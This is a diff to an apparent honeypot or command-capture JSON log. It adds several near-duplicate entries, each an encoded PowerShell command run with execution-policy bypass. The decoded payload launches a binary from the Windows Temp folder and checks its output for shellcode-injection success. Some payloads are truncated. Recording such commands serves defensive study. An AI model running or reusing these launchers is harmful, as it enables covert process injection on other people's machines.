AHIAaQBuAGcAKABbAE0AYQB0AGgAXQA6ADoATQBhAHgAKAAwACwAJABzAC4ATABlAG4AZwB0AGgALQA1ADUAMAAwACkAKQApACAAfQAKAGkAZgAoAFQAZQBzAHQALQBQAGEAdABoACAAJABlACkAewAgACQAcwBlAD0AWwBJAE8ALgBGAGkAbABlAF0AOgA6AFIAZQBhAGQAQQBsAGwAVABlAHgAdAAoACQAZQApADsAIABpAGYAKAAkAHMAZQApAHsAIABXAHIAaQB0AGUALQBPAHUAdABwAHUAdAAgACgAJwBQAE8AVABfAEUAUgBSAD0AJwAgACsAIAAkAHMAZQAuAFMAdQBiAHMAdAByAGkAbgBnACgAMAAsAFsATQBhAHQAaABdADoAOgBNAGkAbgAoADgAMAAwACwAJABzAGUALgBMAGUAbgBnAHQAaAApACkAKQAgAH0AIAB9AAoAJABzAG8AMgA9ACcAJwAKAGkAZgAoAFQAZQBzAHQALQBQAGEAdABoACAAJABvACkAewAgACQAcwBvADIAPQBbAEkATwAuAEYAaQBsAGUAXQA6ADoAUgBlAGEAZABBAGwAbABUAGUAeAB0ACgAJABvACkAIAB9AAoAaQBmACgAKAAkAHMAbwAyACAALQBtAGEAdABjAGgAIAAnACgAPwBpACkAcwBoAGUAbABsAGMAbwBkAGUAIABpAG4AagBlAGMAdABpAG8AbgAgAGMAbwBtAHAAbABlAHQAZQBkACcAKQAgAC0AbwByACAAKAAkAHMAbwAyACAALQBtAGEAdABjAGgAIAAnACgAPwBpACkAaQBuAGoAZQBjAHQAaQBvAG4AIABzAHUAYwBjAGUAZQBkAGUAZAAgAGkAbgAnACkAI …",
+      "category": "other",
+      "times_seen": 1,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-27",
+      "last_seen": "2026-12-27",
+      "answered_by": "canned"
+    },
+    {
+      "command": "powershell.exe -NoP -EP Bypass -EncodedCommand JABFAHIAcgBvAHIAQQBjAHQAaQBvAG4AUAByAGUAZgBlAHIAZQBuAGMAZQA9ACcAUwBpAGwAZQBuAHQAbAB5AEMAbwBuAHQAaQBuAHUAZQAnAAoAJABzAHkAcwA9ACcAQwA6AFwAVQBzAGUAcgBzAFwAUAB1AGIAbABpAGMAXABzAHkAcwB0AGUAbQAuAHQAeAB0ACcACgBmAHUAbgBjAHQAaQBvAG4AIABDAG4AdAAtAEkAIAB7ACAAaQBmACgAVABlAHMAdAAtAFAAYQB0AGgAIAAkAHMAeQBzACkAewAgACQAdAA9AFsASQBPAC4ARgBpAGwAZQBdADoAOgBSAGUAYQBkAEEAbABsAFQAZQB4AHQAKAAkAHMAeQBzACkAOwAgAHIAZQB0AHUAcgBuACAAKABbAHIAZQBnAGUAeABdADoAOgBNAGEAdABjAGgAZQBzACgAJAB0ACwAJwBcAFsASQBOAEoARQBDAFQAXABdAFwAWwBPAEsAXABdACcAKQApAC4AQwBvAHUAbgB0ACAAfQAgAGUAbABzAGUAIAB7ACAAcgBlAHQAdQByAG4AIAAwACAAfQAgAH0ACgBXAHIAaQB0AGUALQBPAHUAdABwAHUAdAAgACgAJwBCAEUARgBPAFIARQBfAEMATgBUAD0AJwAgACsAIAAoAEMAbgB0AC0ASQApACkACgAkAGUAeAA9ACcAQwA6AFwAVwBpAG4AZABvAHcAcwBcAFQAZQBtAHAAXABwAC4AZQB4AGUAJwAKACQAbwA9ACcAQwA6AFwAVQBzAGUAcgBzAFwAUAB1AGIAbABpAGMAXABwAG8AMwAzAGQAOABhAC4AdAB4AHQAJwAKACQAZQA9ACcAQwA6AFwAVQBzAGUAcgBzAFwAUAB1AGIAbABpAGMAXABwAGUAMwAzAGQAOABhAC4AdAB4AHQAJwAKAGkAZgAoAFQAZQBzAHQALQBQAGEAdABoACAAJABvACkAewAgAFIAZQBtAG8AdgBlAC0ASQB0AGUAbQAgACQAbwAgAC0ARgBvAHIAYwBlACAAfQAKAGkAZgAoAFQAZQBzAHQALQBQAGEAdABoACAAJABlACkAewAgAFIAZQBtAG8AdgBlAC0ASQB0AGUAbQAgACQAZQAgAC0ARgBvAHIAYwBlACAAfQAKACQAcAA9AFMAdABhAHIAdAAtAFAAcgBvAGMAZQBzAHMAIAAtAEYAaQBsAGUAUABhAHQAaAAgACQAZQB4ACAALQBBAHIAZwB1AG0AZQBuAHQATABpAHMAdAAgACcAbgBvAHAAYQB1AHMAZQAnACAALQBQAGEAcwBzAFQAaAByAHUAIAAtAFIAZQBkAGkAcgBlAGMAdABTAHQAYQBuAGQAYQByAGQATwB1AHQAcAB1AHQAIAAkAG8AIAAtAFIAZQBkAGkAcgBlAGMAdABTAHQAYQBuAGQAYQByAGQARQByAHIAbwByACAAJABlAAoAJABmAGkAbgA9ACQAcAAuAFcAYQBpAHQARgBvAHIARQB4AGkAdAAoADMAOAAwADAAMAApAAoAVwByAGkAdABlAC0ATwB1AHQAcAB1AHQAIAAoACcARQBYAEkAVABFAEQAPQAnACAAKwAgACQAZgBpAG4ALgBUAG8AUwB0AHIAaQBuAGcAKAApACkACgBTAHQAYQByAHQALQBTAGwAZQBlAHAAIAAtAFMAZQBjAG8AbgBkAHMAIAAyAAoAVwByAGkAdABlAC0ATwB1AHQAcAB1AHQAIAAoACcAQQBGAFQARQBSAF8AQwBOAFQAPQAnACAAKwAgACgAQwBuAHQALQBJACkAKQAKAGkAZgAoAFQAZQBzAHQALQBQAGEAdABoACAAJABvACkAewAgACQAcwA9AFsASQBPAC4ARgBpAGwAZQBdADoAOgBSAGUAYQBkAEEAbABsAFQAZQB4AHQAKAAkAG8AKQA7ACAAVwByAGkAdABlAC0ATwB1AHQAcAB1AHQAIAAoACcAUABPAFQAXwBPAFUAVAA9ACcAIAArACAAJABzAC4AUwB1AGIAcwB0AHIAaQBuAGcAKABbAE0AYQB0AGgAXQA6ADoATQBhAHgAKAAwACwAJABzAC4ATABlAG4AZwB0AGgALQA1ADUAMAAwACkAKQApACAAfQAKAGkAZgAoAFQAZQBzAHQALQBQAGEAdABoACAAJABlACkAewAgACQAcwBlAD0AWwBJAE8ALgBGAGkAbABlAF0AOgA6AFIAZQBhAGQAQQBsAGwAVABlAHgAdAAoACQAZQApADsAIABpAGYAKAAkAHMAZQApAHsAIABXAHIAaQB0AGUALQBPAHUAdABwAHUAdAAgACgAJwBQAE8AVABfAEUAUgBSAD0AJwAgACsAIAAkAHMAZQAuAFMAdQBiAHMAdAByAGkAbgBnACgAMAAsAFsATQBhAHQAaABdADoAOgBNAGkAbgAoADgAMAAwACwAJABzAGUALgBMAGUAbgBnAHQAaAApACkAKQAgAH0AIAB9AAoAJABzAG8AMgA9ACcAJwAKAGkAZgAoAFQAZQBzAHQALQBQAGEAdABoACAAJABvACkAewAgACQAcwBvADIAPQBbAEkATwAuAEYAaQBsAGUAXQA6ADoAUgBlAGEAZABBAGwAbABUAGUAeAB0ACgAJABvACkAIAB9AAoAaQBmACgAKAAkAHMAbwAyACAALQBtAGEAdABjAGgAIAAnACgAPwBpACkAcwBoAGUAbABsAGMAbwBkAGUAIABpAG4AagBlAGMAdABpAG8AbgAgAGMAbwBtAHAAbABlAHQAZQBkACcAKQAgAC0AbwByACAAKAAkAHMAbwAyACAALQBtAGEAdABjAGgAIAAnACgAPwBpACkAaQBuAGoAZQBjAHQAaQBvAG4AIABzAHUAYwBjAGUAZQBkAGUAZAAgAGkAbgAnACkAI …",
+      "category": "other",
+      "times_seen": 1,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-27",
+      "last_seen": "2026-12-27",
+      "answered_by": "canned"
+    },
+    {
       "command": "powershell.exe -NoP -EP Bypass -EncodedCommand JABFAHIAcgBvAHIAQQBjAHQAaQBvAG4AUAByAGUAZgBlAHIAZQBuAGMAZQA9ACcAUwBpAGwAZQBuAHQAbAB5AEMAbwBuAHQAaQBuAHUAZQAnAAoAJABzAHkAcwA9ACcAQwA6AFwAVQBzAGUAcgBzAFwAUAB1AGIAbABpAGMAXABzAHkAcwB0AGUAbQAuAHQAeAB0ACcACgBmAHUAbgBjAHQAaQBvAG4AIABDAG4AdAAtAEkAIAB7ACAAaQBmACgAVABlAHMAdAAtAFAAYQB0AGgAIAAkAHMAeQBzACkAewAgACQAdAA9AFsASQBPAC4ARgBpAGwAZQBdADoAOgBSAGUAYQBkAEEAbABsAFQAZQB4AHQAKAAkAHMAeQBzACkAOwAgAHIAZQB0AHUAcgBuACAAKABbAHIAZQBnAGUAeABdADoAOgBNAGEAdABjAGgAZQBzACgAJAB0ACwAJwBcAFsASQBOAEoARQBDAFQAXABdAFwAWwBPAEsAXABdACcAKQApAC4AQwBvAHUAbgB0ACAAfQAgAGUAbABzAGUAIAB7ACAAcgBlAHQAdQByAG4AIAAwACAAfQAgAH0ACgBXAHIAaQB0AGUALQBPAHUAdABwAHUAdAAgACgAJwBCAEUARgBPAFIARQBfAEMATgBUAD0AJwAgACsAIAAoAEMAbgB0AC0ASQApACkACgAkAGUAeAA9ACcAQwA6AFwAVwBpAG4AZABvAHcAcwBcAFQAZQBtAHAAXABwAC4AZQB4AGUAJwAKACQAbwA9ACcAQwA6AFwAVQBzAGUAcgBzAFwAUAB1AGIAbABpAGMAXABwAG8ANQBjAGQANwA5AC4AdAB4AHQAJwAKACQAZQA9ACcAQwA6AFwAVQBzAGUAcgBzAFwAUAB1AGIAbABpAGMAXABwAGUANQBjAGQANwA5AC4AdAB4AHQAJwAKAGkAZgAoAFQAZQBzAHQALQBQAGEAdABoACAAJABvACkAewAgAFIAZQBtAG8AdgBlAC0ASQB0AGUAbQAgACQAbwAgAC0ARgBvAHIAYwBlACAAfQAKAGkAZgAoAFQAZQBzAHQALQBQAGEAdABoACAAJABlACkAewAgAFIAZQBtAG8AdgBlAC0ASQB0AGUAbQAgACQAZQAgAC0ARgBvAHIAYwBlACAAfQAKACQAcAA9AFMAdABhAHIAdAAtAFAAcgBvAGMAZQBzAHMAIAAtAEYAaQBsAGUAUABhAHQAaAAgACQAZQB4ACAALQBBAHIAZwB1AG0AZQBuAHQATABpAHMAdAAgACcAbgBvAHAAYQB1AHMAZQAnACAALQBQAGEAcwBzAFQAaAByAHUAIAAtAFIAZQBkAGkAcgBlAGMAdABTAHQAYQBuAGQAYQByAGQATwB1AHQAcAB1AHQAIAAkAG8AIAAtAFIAZQBkAGkAcgBlAGMAdABTAHQAYQBuAGQAYQByAGQARQByAHIAbwByACAAJABlAAoAJABmAGkAbgA9ACQAcAAuAFcAYQBpAHQARgBvAHIARQB4AGkAdAAoADMAOAAwADAAMAApAAoAVwByAGkAdABlAC0ATwB1AHQAcAB1AHQAIAAoACcARQBYAEkAVABFAEQAPQAnACAAKwAgACQAZgBpAG4ALgBUAG8AUwB0AHIAaQBuAGcAKAApACkACgBTAHQAYQByAHQALQBTAGwAZQBlAHAAIAAtAFMAZQBjAG8AbgBkAHMAIAAyAAoAVwByAGkAdABlAC0ATwB1AHQAcAB1AHQAIAAoACcAQQBGAFQARQBSAF8AQwBOAFQAPQAnACAAKwAgACgAQwBuAHQALQBJACkAKQAKAGkAZgAoAFQAZQBzAHQALQBQAGEAdABoACAAJABvACkAewAgACQAcwA9AFsASQBPAC4ARgBpAGwAZQBdADoAOgBSAGUAYQBkAEEAbABsAFQAZQB4AHQAKAAkAG8AKQA7ACAAVwByAGkAdABlAC0ATwB1AHQAcAB1AHQAIAAoACcAUABPAFQAXwBPAFUAVAA9ACcAIAArACAAJABzAC4AUwB1AGIAcwB0AHIAaQBuAGcAKABbAE0AYQB0AGgAXQA6ADoATQBhAHgAKAAwACwAJABzAC4ATABlAG4AZwB0AGgALQA1ADUAMAAwACkAKQApACAAfQAKAGkAZgAoAFQAZQBzAHQALQBQAGEAdABoACAAJABlACkAewAgACQAcwBlAD0AWwBJAE8ALgBGAGkAbABlAF0AOgA6AFIAZQBhAGQAQQBsAGwAVABlAHgAdAAoACQAZQApADsAIABpAGYAKAAkAHMAZQApAHsAIABXAHIAaQB0AGUALQBPAHUAdABwAHUAdAAgACgAJwBQAE8AVABfAEUAUgBSAD0AJwAgACsAIAAkAHMAZQAuAFMAdQBiAHMAdAByAGkAbgBnACgAMAAsAFsATQBhAHQAaABdADoAOgBNAGkAbgAoADgAMAAwACwAJABzAGUALgBMAGUAbgBnAHQAaAApACkAKQAgAH0AIAB9AAoAJABzAG8AMgA9ACcAJwAKAGkAZgAoAFQAZQBzAHQALQBQAGEAdABoACAAJABvACkAewAgACQAcwBvADIAPQBbAEkATwAuAEYAaQBsAGUAXQA6ADoAUgBlAGEAZABBAGwAbABUAGUAeAB0ACgAJABvACkAIAB9AAoAaQBmACgAKAAkAHMAbwAyACAALQBtAGEAdABjAGgAIAAnACgAPwBpACkAcwBoAGUAbABsAGMAbwBkAGUAIABpAG4AagBlAGMAdABpAG8AbgAgAGMAbwBtAHAAbABlAHQAZQBkACcAKQAgAC0AbwByACAAKAAkAHMAbwAyACAALQBtAGEAdABjAGgAIAAnACgAPwBpACkAaQBuAGoAZQBjAHQAaQBvAG4AIABzAHUAYwBjAGUAZQBkAGUAZAAgAGkAbgAnACkAI …",
       "category": "other",
       "times_seen": 1,
@@ -100296,7 +100548,34 @@
       "answered_by": "canned"
     },
     {
+      "command": "powershell.exe -NoP -EP Bypass -EncodedCommand JABFAHIAcgBvAHIAQQBjAHQAaQBvAG4AUAByAGUAZgBlAHIAZQBuAGMAZQA9ACcAUwBpAGwAZQBuAHQAbAB5AEMAbwBuAHQAaQBuAHUAZQAnAAoAJABzAHkAcwA9ACcAQwA6AFwAVQBzAGUAcgBzAFwAUAB1AGIAbABpAGMAXABzAHkAcwB0AGUAbQAuAHQAeAB0ACcACgBmAHUAbgBjAHQAaQBvAG4AIABDAG4AdAAtAEkAIAB7ACAAaQBmACgAVABlAHMAdAAtAFAAYQB0AGgAIAAkAHMAeQBzACkAewAgACQAdAA9AFsASQBPAC4ARgBpAGwAZQBdADoAOgBSAGUAYQBkAEEAbABsAFQAZQB4AHQAKAAkAHMAeQBzACkAOwAgAHIAZQB0AHUAcgBuACAAKABbAHIAZQBnAGUAeABdADoAOgBNAGEAdABjAGgAZQBzACgAJAB0ACwAJwBcAFsASQBOAEoARQBDAFQAXABdAFwAWwBPAEsAXABdACcAKQApAC4AQwBvAHUAbgB0ACAAfQAgAGUAbABzAGUAIAB7ACAAcgBlAHQAdQByAG4AIAAwACAAfQAgAH0ACgBXAHIAaQB0AGUALQBPAHUAdABwAHUAdAAgACgAJwBCAEUARgBPAFIARQBfAEMATgBUAD0AJwAgACsAIAAoAEMAbgB0AC0ASQApACkACgAkAGUAeAA9ACcAQwA6AFwAVwBpAG4AZABvAHcAcwBcAFQAZQBtAHAAXABwAC4AZQB4AGUAJwAKACQAbwA9ACcAQwA6AFwAVQBzAGUAcgBzAFwAUAB1AGIAbABpAGMAXABwAG8AYgAzAGYANQA3AC4AdAB4AHQAJwAKACQAZQA9ACcAQwA6AFwAVQBzAGUAcgBzAFwAUAB1AGIAbABpAGMAXABwAGUAYgAzAGYANQA3AC4AdAB4AHQAJwAKAGkAZgAoAFQAZQBzAHQALQBQAGEAdABoACAAJABvACkAewAgAFIAZQBtAG8AdgBlAC0ASQB0AGUAbQAgACQAbwAgAC0ARgBvAHIAYwBlACAAfQAKAGkAZgAoAFQAZQBzAHQALQBQAGEAdABoACAAJABlACkAewAgAFIAZQBtAG8AdgBlAC0ASQB0AGUAbQAgACQAZQAgAC0ARgBvAHIAYwBlACAAfQAKACQAcAA9AFMAdABhAHIAdAAtAFAAcgBvAGMAZQBzAHMAIAAtAEYAaQBsAGUAUABhAHQAaAAgACQAZQB4ACAALQBBAHIAZwB1AG0AZQBuAHQATABpAHMAdAAgACcAbgBvAHAAYQB1AHMAZQAnACAALQBQAGEAcwBzAFQAaAByAHUAIAAtAFIAZQBkAGkAcgBlAGMAdABTAHQAYQBuAGQAYQByAGQATwB1AHQAcAB1AHQAIAAkAG8AIAAtAFIAZQBkAGkAcgBlAGMAdABTAHQAYQBuAGQAYQByAGQARQByAHIAbwByACAAJABlAAoAJABmAGkAbgA9ACQAcAAuAFcAYQBpAHQARgBvAHIARQB4AGkAdAAoADMAOAAwADAAMAApAAoAVwByAGkAdABlAC0ATwB1AHQAcAB1AHQAIAAoACcARQBYAEkAVABFAEQAPQAnACAAKwAgACQAZgBpAG4ALgBUAG8AUwB0AHIAaQBuAGcAKAApACkACgBTAHQAYQByAHQALQBTAGwAZQBlAHAAIAAtAFMAZQBjAG8AbgBkAHMAIAAyAAoAVwByAGkAdABlAC0ATwB1AHQAcAB1AHQAIAAoACcAQQBGAFQARQBSAF8AQwBOAFQAPQAnACAAKwAgACgAQwBuAHQALQBJACkAKQAKAGkAZgAoAFQAZQBzAHQALQBQAGEAdABoACAAJABvACkAewAgACQAcwA9AFsASQBPAC4ARgBpAGwAZQBdADoAOgBSAGUAYQBkAEEAbABsAFQAZQB4AHQAKAAkAG8AKQA7ACAAVwByAGkAdABlAC0ATwB1AHQAcAB1AHQAIAAoACcAUABPAFQAXwBPAFUAVAA9ACcAIAArACAAJABzAC4AUwB1AGIAcwB0AHIAaQBuAGcAKABbAE0AYQB0AGgAXQA6ADoATQBhAHgAKAAwACwAJABzAC4ATABlAG4AZwB0AGgALQA1ADUAMAAwACkAKQApACAAfQAKAGkAZgAoAFQAZQBzAHQALQBQAGEAdABoACAAJABlACkAewAgACQAcwBlAD0AWwBJAE8ALgBGAGkAbABlAF0AOgA6AFIAZQBhAGQAQQBsAGwAVABlAHgAdAAoACQAZQApADsAIABpAGYAKAAkAHMAZQApAHsAIABXAHIAaQB0AGUALQBPAHUAdABwAHUAdAAgACgAJwBQAE8AVABfAEUAUgBSAD0AJwAgACsAIAAkAHMAZQAuAFMAdQBiAHMAdAByAGkAbgBnACgAMAAsAFsATQBhAHQAaABdADoAOgBNAGkAbgAoADgAMAAwACwAJABzAGUALgBMAGUAbgBnAHQAaAApACkAKQAgAH0AIAB9AAoAJABzAG8AMgA9ACcAJwAKAGkAZgAoAFQAZQBzAHQALQBQAGEAdABoACAAJABvACkAewAgACQAcwBvADIAPQBbAEkATwAuAEYAaQBsAGUAXQA6ADoAUgBlAGEAZABBAGwAbABUAGUAeAB0ACgAJABvACkAIAB9AAoAaQBmACgAKAAkAHMAbwAyACAALQBtAGEAdABjAGgAIAAnACgAPwBpACkAcwBoAGUAbABsAGMAbwBkAGUAIABpAG4AagBlAGMAdABpAG8AbgAgAGMAbwBtAHAAbABlAHQAZQBkACcAKQAgAC0AbwByACAAKAAkAHMAbwAyACAALQBtAGEAdABjAGgAIAAnACgAPwBpACkAaQBuAGoAZQBjAHQAaQBvAG4AIABzAHUAYwBjAGUAZQBkAGUAZAAgAGkAbgAnACkAI …",
+      "category": "other",
+      "times_seen": 1,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-27",
+      "last_seen": "2026-12-27",
+      "answered_by": "canned"
+    },
+    {
       "command": "powershell.exe -NoP -EP Bypass -EncodedCommand JABFAHIAcgBvAHIAQQBjAHQAaQBvAG4AUAByAGUAZgBlAHIAZQBuAGMAZQA9ACcAUwBpAGwAZQBuAHQAbAB5AEMAbwBuAHQAaQBuAHUAZQAnAAoAJABzAHkAcwA9ACcAQwA6AFwAVQBzAGUAcgBzAFwAUAB1AGIAbABpAGMAXABzAHkAcwB0AGUAbQAuAHQAeAB0ACcACgBmAHUAbgBjAHQAaQBvAG4AIABDAG4AdAAtAEkAIAB7ACAAaQBmACgAVABlAHMAdAAtAFAAYQB0AGgAIAAkAHMAeQBzACkAewAgACQAdAA9AFsASQBPAC4ARgBpAGwAZQBdADoAOgBSAGUAYQBkAEEAbABsAFQAZQB4AHQAKAAkAHMAeQBzACkAOwAgAHIAZQB0AHUAcgBuACAAKABbAHIAZQBnAGUAeABdADoAOgBNAGEAdABjAGgAZQBzACgAJAB0ACwAJwBcAFsASQBOAEoARQBDAFQAXABdAFwAWwBPAEsAXABdACcAKQApAC4AQwBvAHUAbgB0ACAAfQAgAGUAbABzAGUAIAB7ACAAcgBlAHQAdQByAG4AIAAwACAAfQAgAH0ACgBXAHIAaQB0AGUALQBPAHUAdABwAHUAdAAgACgAJwBCAEUARgBPAFIARQBfAEMATgBUAD0AJwAgACsAIAAoAEMAbgB0AC0ASQApACkACgAkAGUAeAA9ACcAQwA6AFwAVwBpAG4AZABvAHcAcwBcAFQAZQBtAHAAXABwAC4AZQB4AGUAJwAKACQAbwA9ACcAQwA6AFwAVQBzAGUAcgBzAFwAUAB1AGIAbABpAGMAXABwAG8AYwAyAGUAMAA5AC4AdAB4AHQAJwAKACQAZQA9ACcAQwA6AFwAVQBzAGUAcgBzAFwAUAB1AGIAbABpAGMAXABwAGUAYwAyAGUAMAA5AC4AdAB4AHQAJwAKAGkAZgAoAFQAZQBzAHQALQBQAGEAdABoACAAJABvACkAewAgAFIAZQBtAG8AdgBlAC0ASQB0AGUAbQAgACQAbwAgAC0ARgBvAHIAYwBlACAAfQAKAGkAZgAoAFQAZQBzAHQALQBQAGEAdABoACAAJABlACkAewAgAFIAZQBtAG8AdgBlAC0ASQB0AGUAbQAgACQAZQAgAC0ARgBvAHIAYwBlACAAfQAKACQAcAA9AFMAdABhAHIAdAAtAFAAcgBvAGMAZQBzAHMAIAAtAEYAaQBsAGUAUABhAHQAaAAgACQAZQB4ACAALQBBAHIAZwB1AG0AZQBuAHQATABpAHMAdAAgACcAbgBvAHAAYQB1AHMAZQAnACAALQBQAGEAcwBzAFQAaAByAHUAIAAtAFIAZQBkAGkAcgBlAGMAdABTAHQAYQBuAGQAYQByAGQATwB1AHQAcAB1AHQAIAAkAG8AIAAtAFIAZQBkAGkAcgBlAGMAdABTAHQAYQBuAGQAYQByAGQARQByAHIAbwByACAAJABlAAoAJABmAGkAbgA9ACQAcAAuAFcAYQBpAHQARgBvAHIARQB4AGkAdAAoADMAOAAwADAAMAApAAoAVwByAGkAdABlAC0ATwB1AHQAcAB1AHQAIAAoACcARQBYAEkAVABFAEQAPQAnACAAKwAgACQAZgBpAG4ALgBUAG8AUwB0AHIAaQBuAGcAKAApACkACgBTAHQAYQByAHQALQBTAGwAZQBlAHAAIAAtAFMAZQBjAG8AbgBkAHMAIAAyAAoAVwByAGkAdABlAC0ATwB1AHQAcAB1AHQAIAAoACcAQQBGAFQARQBSAF8AQwBOAFQAPQAnACAAKwAgACgAQwBuAHQALQBJACkAKQAKAGkAZgAoAFQAZQBzAHQALQBQAGEAdABoACAAJABvACkAewAgACQAcwA9AFsASQBPAC4ARgBpAGwAZQBdADoAOgBSAGUAYQBkAEEAbABsAFQAZQB4AHQAKAAkAG8AKQA7ACAAVwByAGkAdABlAC0ATwB1AHQAcAB1AHQAIAAoACcAUABPAFQAXwBPAFUAVAA9ACcAIAArACAAJABzAC4AUwB1AGIAcwB0AHIAaQBuAGcAKABbAE0AYQB0AGgAXQA6ADoATQBhAHgAKAAwACwAJABzAC4ATABlAG4AZwB0AGgALQA1ADUAMAAwACkAKQApACAAfQAKAGkAZgAoAFQAZQBzAHQALQBQAGEAdABoACAAJABlACkAewAgACQAcwBlAD0AWwBJAE8ALgBGAGkAbABlAF0AOgA6AFIAZQBhAGQAQQBsAGwAVABlAHgAdAAoACQAZQApADsAIABpAGYAKAAkAHMAZQApAHsAIABXAHIAaQB0AGUALQBPAHUAdABwAHUAdAAgACgAJwBQAE8AVABfAEUAUgBSAD0AJwAgACsAIAAkAHMAZQAuAFMAdQBiAHMAdAByAGkAbgBnACgAMAAsAFsATQBhAHQAaABdADoAOgBNAGkAbgAoADgAMAAwACwAJABzAGUALgBMAGUAbgBnAHQAaAApACkAKQAgAH0AIAB9AAoAJABzAG8AMgA9ACcAJwAKAGkAZgAoAFQAZQBzAHQALQBQAGEAdABoACAAJABvACkAewAgACQAcwBvADIAPQBbAEkATwAuAEYAaQBsAGUAXQA6ADoAUgBlAGEAZABBAGwAbABUAGUAeAB0ACgAJABvACkAIAB9AAoAaQBmACgAKAAkAHMAbwAyACAALQBtAGEAdABjAGgAIAAnACgAPwBpACkAcwBoAGUAbABsAGMAbwBkAGUAIABpAG4AagBlAGMAdABpAG8AbgAgAGMAbwBtAHAAbABlAHQAZQBkACcAKQAgAC0AbwByACAAKAAkAHMAbwAyACAALQBtAGEAdABjAGgAIAAnACgAPwBpACkAaQBuAGoAZQBjAHQAaQBvAG4AIABzAHUAYwBjAGUAZQBkAGUAZAAgAGkAbgAnACkAI …",
+      "category": "other",
+      "times_seen": 1,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-27",
+      "last_seen": "2026-12-27",
+      "answered_by": "canned"
+    },
+    {
+      "command": "powershell.exe -NoP -EP Bypass -EncodedCommand JABFAHIAcgBvAHIAQQBjAHQAaQBvAG4AUAByAGUAZgBlAHIAZQBuAGMAZQA9ACcAUwBpAGwAZQBuAHQAbAB5AEMAbwBuAHQAaQBuAHUAZQAnAAoAJABzAHkAcwA9ACcAQwA6AFwAVQBzAGUAcgBzAFwAUAB1AGIAbABpAGMAXABzAHkAcwB0AGUAbQAuAHQAeAB0ACcACgBmAHUAbgBjAHQAaQBvAG4AIABDAG4AdAAtAEkAIAB7ACAAaQBmACgAVABlAHMAdAAtAFAAYQB0AGgAIAAkAHMAeQBzACkAewAgACQAdAA9AFsASQBPAC4ARgBpAGwAZQBdADoAOgBSAGUAYQBkAEEAbABsAFQAZQB4AHQAKAAkAHMAeQBzACkAOwAgAHIAZQB0AHUAcgBuACAAKABbAHIAZQBnAGUAeABdADoAOgBNAGEAdABjAGgAZQBzACgAJAB0ACwAJwBcAFsASQBOAEoARQBDAFQAXABdAFwAWwBPAEsAXABdACcAKQApAC4AQwBvAHUAbgB0ACAAfQAgAGUAbABzAGUAIAB7ACAAcgBlAHQAdQByAG4AIAAwACAAfQAgAH0ACgBXAHIAaQB0AGUALQBPAHUAdABwAHUAdAAgACgAJwBCAEUARgBPAFIARQBfAEMATgBUAD0AJwAgACsAIAAoAEMAbgB0AC0ASQApACkACgAkAGUAeAA9ACcAQwA6AFwAVwBpAG4AZABvAHcAcwBcAFQAZQBtAHAAXABwAC4AZQB4AGUAJwAKACQAbwA9ACcAQwA6AFwAVQBzAGUAcgBzAFwAUAB1AGIAbABpAGMAXABwAG8AZQA4AGEAZgBlAC4AdAB4AHQAJwAKACQAZQA9ACcAQwA6AFwAVQBzAGUAcgBzAFwAUAB1AGIAbABpAGMAXABwAGUAZQA4AGEAZgBlAC4AdAB4AHQAJwAKAGkAZgAoAFQAZQBzAHQALQBQAGEAdABoACAAJABvACkAewAgAFIAZQBtAG8AdgBlAC0ASQB0AGUAbQAgACQAbwAgAC0ARgBvAHIAYwBlACAAfQAKAGkAZgAoAFQAZQBzAHQALQBQAGEAdABoACAAJABlACkAewAgAFIAZQBtAG8AdgBlAC0ASQB0AGUAbQAgACQAZQAgAC0ARgBvAHIAYwBlACAAfQAKACQAcAA9AFMAdABhAHIAdAAtAFAAcgBvAGMAZQBzAHMAIAAtAEYAaQBsAGUAUABhAHQAaAAgACQAZQB4ACAALQBBAHIAZwB1AG0AZQBuAHQATABpAHMAdAAgACcAbgBvAHAAYQB1AHMAZQAnACAALQBQAGEAcwBzAFQAaAByAHUAIAAtAFIAZQBkAGkAcgBlAGMAdABTAHQAYQBuAGQAYQByAGQATwB1AHQAcAB1AHQAIAAkAG8AIAAtAFIAZQBkAGkAcgBlAGMAdABTAHQAYQBuAGQAYQByAGQARQByAHIAbwByACAAJABlAAoAJABmAGkAbgA9ACQAcAAuAFcAYQBpAHQARgBvAHIARQB4AGkAdAAoADMAOAAwADAAMAApAAoAVwByAGkAdABlAC0ATwB1AHQAcAB1AHQAIAAoACcARQBYAEkAVABFAEQAPQAnACAAKwAgACQAZgBpAG4ALgBUAG8AUwB0AHIAaQBuAGcAKAApACkACgBTAHQAYQByAHQALQBTAGwAZQBlAHAAIAAtAFMAZQBjAG8AbgBkAHMAIAAyAAoAVwByAGkAdABlAC0ATwB1AHQAcAB1AHQAIAAoACcAQQBGAFQARQBSAF8AQwBOAFQAPQAnACAAKwAgACgAQwBuAHQALQBJACkAKQAKAGkAZgAoAFQAZQBzAHQALQBQAGEAdABoACAAJABvACkAewAgACQAcwA9AFsASQBPAC4ARgBpAGwAZQBdADoAOgBSAGUAYQBkAEEAbABsAFQAZQB4AHQAKAAkAG8AKQA7ACAAVwByAGkAdABlAC0ATwB1AHQAcAB1AHQAIAAoACcAUABPAFQAXwBPAFUAVAA9ACcAIAArACAAJABzAC4AUwB1AGIAcwB0AHIAaQBuAGcAKABbAE0AYQB0AGgAXQA6ADoATQBhAHgAKAAwACwAJABzAC4ATABlAG4AZwB0AGgALQA1ADUAMAAwACkAKQApACAAfQAKAGkAZgAoAFQAZQBzAHQALQBQAGEAdABoACAAJABlACkAewAgACQAcwBlAD0AWwBJAE8ALgBGAGkAbABlAF0AOgA6AFIAZQBhAGQAQQBsAGwAVABlAHgAdAAoACQAZQApADsAIABpAGYAKAAkAHMAZQApAHsAIABXAHIAaQB0AGUALQBPAHUAdABwAHUAdAAgACgAJwBQAE8AVABfAEUAUgBSAD0AJwAgACsAIAAkAHMAZQAuAFMAdQBiAHMAdAByAGkAbgBnACgAMAAsAFsATQBhAHQAaABdADoAOgBNAGkAbgAoADgAMAAwACwAJABzAGUALgBMAGUAbgBnAHQAaAApACkAKQAgAH0AIAB9AAoAJABzAG8AMgA9ACcAJwAKAGkAZgAoAFQAZQBzAHQALQBQAGEAdABoACAAJABvACkAewAgACQAcwBvADIAPQBbAEkATwAuAEYAaQBsAGUAXQA6ADoAUgBlAGEAZABBAGwAbABUAGUAeAB0ACgAJABvACkAIAB9AAoAaQBmACgAKAAkAHMAbwAyACAALQBtAGEAdABjAGgAIAAnACgAPwBpACkAcwBoAGUAbABsAGMAbwBkAGUAIABpAG4AagBlAGMAdABpAG8AbgAgAGMAbwB